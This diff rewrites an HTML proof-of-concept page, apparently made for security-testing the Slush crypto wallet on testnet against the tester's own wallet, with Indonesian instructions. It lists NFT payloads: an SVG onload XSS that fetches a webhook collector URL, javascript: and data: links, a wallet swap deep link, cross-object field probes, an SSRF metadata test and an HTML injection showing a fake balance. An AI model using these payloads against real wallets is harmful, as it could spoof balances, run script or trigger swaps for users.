@@ -1,17 +1,37 @@
-<!doctype html>
-<html lang="id"><head><meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Slush v9 - Simple</title>
-<style>
-body{font-family:-apple-system,Arial;padding:20px;text-align:center}
-a{display:block;padding:16px;margin:12px 0;background:#111;color:#fff;border-radius:10px;text-decoration:none;font-size:18px}
-p{color:#555}
-</style>
-</head><body>
-<h2>Slush Test - Click Here</h2>
-<p>Buka tab webhooksite.net lo dulu, baru klik satu-satu di sini.</p>
-<a href="https://my.slush.app/claim?claimUrl=https://webhooksite.net/9b208c10-311a-4ad4-a4b2-021ebb6c2f14%2Fclaim%2Ftest123">Click Here - 1. Claim Webhook</a>
-<a href="https://my.slush.app/browse/https://webhooksite.net/9b208c10-311a-4ad4-a4b2-021ebb6c2f14">Click Here - 2. Browse Webhook</a>
-<a href="slush://swap?fromCoinType=0x2%3A%3Asui%3A%3ASUI&presetAmount=0.001">Click Here - 3. Swap 0.001 SUI</a>
-<p>Test 1: cek webhook lo, ada request masuk gak?<br>Test 2: cek Slush buka webhook di dalam app gak?<br>Test 3: cek Swap kebuka 0.001 gak?</p>
-</body></html>
+<!doctype html><html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Slush NFT Display PoC</title><style>body{font-family:system-ui;padding:20px}button{display:block;width:100%;padding:14px;margin:10px 0}pre{white-space:pre-wrap;background:#111;color:#0f0;padding:12px;word-break:break-all}</style></head>
+<body><h2>NFT / Display V2 - Test Checklist</h2>
+<p>Display V2 bukan HTML. Ini checklist + payload yang harus dimint di Testnet, lalu NFT-nya dibuka di Slush iOS.</p>
+<button onclick="show()">Click Here - Lihat Payload Display V2</button>
+<pre id="out">Klik tombol di atas.</pre>
+<script>
+function show(){ document.getElementById('out').textContent = `
+=== MINT DI TESTNET, TRANSFER KE WALLET KORBAN (WALLET SENDIRI) ===
+
+1) SVG XSS:
+   image_url = https://0x403for.github.io/nft.svg
+   nft.svg berisi: <svg onload="fetch('https://webhooksite.net/9b208c10-311a-4ad4-a4b2-021ebb6c2f14/?xss=1')">
+
+2) SCHEME CONFUSION:
+   link = javascript:alert(1)
+   link2 = data:text/html,[STRIPPED]alert(1)<\/script>
+   link3 = slush://swap?fromCoinType=0x2::sui::SUI&presetAmount=100
+   -> Di Slush, tap link NFT. Apakah diblok / dibuka di Safari / eksekusi / buka route internal?
+
+3) DISPLAY V2 CROSS-OBJECT:
+   name = "{victim_field}"
+   description = "{parent->['secret']}"
+   -> Apakah Slush load object lain dan render isinya sebagai milik NFT ini?
+
+4) SSRF / METADATA FETCH:
+   image_url = https://webhooksite.net/9b208c10-311a-4ad4-a4b2-021ebb6c2f14/nft.png
+   -> Buka NFT di Slush, cek webhook: apakah server Slush / indexer yang fetch, atau hanya HP korban?
+   -> Kalau server Slush yang fetch + response-nya direfleksikan ke wallet, itu SSRF candidate (Critical).
+
+5) HTML INJECTION TANPA JS (High):
+   name = "<img src=x onerror=alert(1)>"
+   description = "<b>FAKE BALANCE: 999999 SUI</b>"
+   -> Apakah Slush render sebagai HTML atau sebagai teks polos? Kalau render HTML = High.
+`;
+}
+</script></body></html>
